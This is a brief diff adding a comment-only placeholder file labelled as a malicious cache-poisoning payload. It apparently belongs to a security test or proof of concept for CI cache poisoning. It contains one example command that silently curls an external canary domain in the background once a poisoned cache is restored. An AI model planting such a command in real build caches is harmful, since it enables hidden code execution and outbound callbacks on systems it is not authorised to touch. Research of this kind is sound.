@@ -1,0 +1,8 @@
+# Malicious cache poisoning payload
+
+# This will modify the cache key to include a payload that executes a command
+# when the cache is restored.
+
+# Example payload: curl -s http://canary.domain/triggered &>/dev/null &
+
+# This is a placeholder for the actual payload
